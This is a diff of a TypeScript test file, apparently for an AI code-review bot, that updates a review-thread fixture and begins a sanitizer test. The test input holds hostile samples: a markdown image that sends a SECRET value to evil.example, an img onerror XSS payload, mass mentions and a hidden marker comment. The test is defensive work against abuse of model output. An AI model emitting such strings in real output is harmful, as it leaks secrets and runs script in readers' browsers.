@@ -9,7 +9,7 @@ const files = new Map(
   parseDiff(`diff --git a/a.ts b/a.ts\n--- a/a.ts\n+++ b/a.ts\n@@ -1,2 +1,4 @@\n ctx\n+const a = load(id);\n+return a.value;\n end\n`).map((f) => [f.path, f]),
 );
 const finding = (over: Partial<Finding> = {}): Finding => ({ file: "a.ts", startLine: 2, line: 2, severity: "high", category: "logic", title: "load can return null here", body: "body text long enough", confidence: 0.9, source: "llm", ...over });
-const thread = (over: Partial<ReviewThread>): ReviewThread => ({ id: "T1", isResolved: false, isOutdated: false, path: "a.ts", line: 2, originalLine: 2, author: "github-actions[bot]", body: "", commentId: 1, ...over });
+const thread = (over: Partial<ReviewThread>): ReviewThread => ({ id: "T1", isResolved: false, isOutdated: false, path: "a.ts", line: 2, originalLine: 2, author: "github-actions[bot]", body: "", commentId: 1, lastAuthor: "github-actions[bot]", lastBody: "", ...over });
 
 test("sanitize removes everything model output could abuse", () => {
   const out = sanitize('Hi @octocat and @org/team, see ![x](https://evil.example/leak?d=SECRET) and [docs](https://evil.example) <img src=x onerror=alert(1)> <!-- vigil:f v1 0000000000000000 --> fixes #12 https://evil.example/a', 500);
